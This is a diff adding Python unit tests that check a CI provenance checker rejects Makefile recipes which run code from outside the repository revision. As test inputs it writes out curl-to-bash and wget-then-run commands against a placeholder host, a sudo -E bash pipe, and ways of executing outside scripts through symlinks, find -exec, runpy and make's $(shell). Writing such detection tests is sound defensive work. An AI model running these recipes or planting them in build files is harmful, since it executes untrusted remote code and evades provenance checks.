@@ -1712,5 +1712,114 @@ class A1BudgetProvenanceTests(unittest.TestCase):
                 self.assertEqual(0, decision.exit_code, decision)
 
 
+class A1BudgetProvenanceRound3Tests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 audit A1 round 3 at 07c5b93.
+
+    CTO ruling: a budget bounds time, never provenance. The provenance scan
+    at 07c5b93 still lets each recipe below run or load code from outside the
+    revision as BUDGETED_FULL exit 0. Only the budgeted path is asserted.
+    """
+
+    def setUp(self) -> None:
+        self._tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self._tmp.name) / "repo"
+        self.root.mkdir()
+        outside = Path(self._tmp.name) / "outside"
+        outside.mkdir()
+        (outside / "run.sh").write_text("pytest\n", encoding="utf-8")
+        (self.root / "ops").mkdir()
+        (self.root / "ops" / "dirlink").symlink_to(outside)
+        write(self.root, "ops/ok.sh", "echo ok\n")
+
+    def tearDown(self) -> None:
+        self._tmp.cleanup()
+
+    def _assert_cases(self, cases: dict[str, tuple[str, str]]) -> None:
+        for name, (recipe, prelude) in cases.items():
+            with self.subTest(case=name):
+                _consumer(self.root, prelude + _repo_mk(recipe), budget=60)
+                decision = judge(self.root)
+                self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+                self.assertEqual(1, decision.exit_code, decision)
+
+    def test_a1_budget_keeps_wrapped_outside_execution_failing(self) -> None:
+        # timeout/stdbuf are not pass-through words; `nice -n 5` hides the
+        # command behind the option value.
+        self._assert_cases(
+            {
+                "timeout": ("timeout 60 bash ../outside/run.sh", ""),
+                "nice_n": ("nice -n 5 bash ../outside/run.sh", ""),
+                "stdbuf": ("stdbuf -oL bash ../outside/run.sh", ""),
+            }
+        )
+
+    def test_a1_budget_keeps_fetch_and_execute_variants_failing(self) -> None:
+        url = "https://example.invalid/x.sh"
+        self._assert_cases(
+            {
+                "curl_tee_bash": (f"curl -s {url} | tee x.sh | bash", ""),
+                "curl_sudo_E_bash": (f"curl -s {url} | sudo -E bash", ""),
+                "curl_download_then_run": (
+                    f"curl -so fetched.sh {url} && bash fetched.sh",
+                    "",
+                ),
+                "wget_download_then_run": (f"wget -q {url} && sh x.sh", ""),
+            }
+        )
+
+    def test_a1_budget_keeps_cd_into_a_symlink_leaving_the_revision_failing(
+        self,
+    ) -> None:
+        # _leaves_revision is lexical; ops/dirlink resolves outside.
+        self._assert_cases({"cd_symlink_dir": ("cd ops/dirlink && pytest", "")})
+
+    def test_a1_budget_keeps_subshell_cd_outside_failing(self) -> None:
+        self._assert_cases({"subshell_cd": ("(cd .. && pytest)", "")})
+
+    def test_a1_budget_keeps_outside_code_piped_or_found_into_a_shell_failing(
+        self,
+    ) -> None:
+        self._assert_cases(
+            {
+                "cat_pipe_bash": ("cat ../outside/run.sh | bash", ""),
+                "find_exec_bash": (
+                    "find .. -name run.sh -exec bash {} \;",
+                    "",
+                ),
+                "python_c_run_path": (
+                    'python3 -c "import runpy; '
+                    "runpy.run_path('/opt/elsewhere/x.py')\"",
+                    "",
+                ),
+            }
+        )
+
+    def test_a1_budget_keeps_make_shell_function_outside_failing(self) -> None:
+        # $(shell ...) runs when make reads the Makefile, before any recipe.
+        self._assert_cases(
+            {
+                "shell_function": (
+                    "bash ops/ok.sh",
+                    "X := $(shell bash ../outside/run.sh)\n",
+                )
+            }
+        )
+
+    def test_a1_budget_keeps_git_fetched_code_failing(self) -> None:
+        self._assert_cases(
+            {
+                "submodule_then_make": (
+                    "git submodule update --init && $(MAKE) -C vendor/lib test",
+                    "",
+                ),
+                "fetch_checkout_then_pytest": (
+                    "git fetch origin other && git checkout FETCH_HEAD -- tests "
+                    "&& pytest",
+                    "",
+                ),
+            }
+        )
+
+
 if __name__ == "__main__":
     unittest.main()
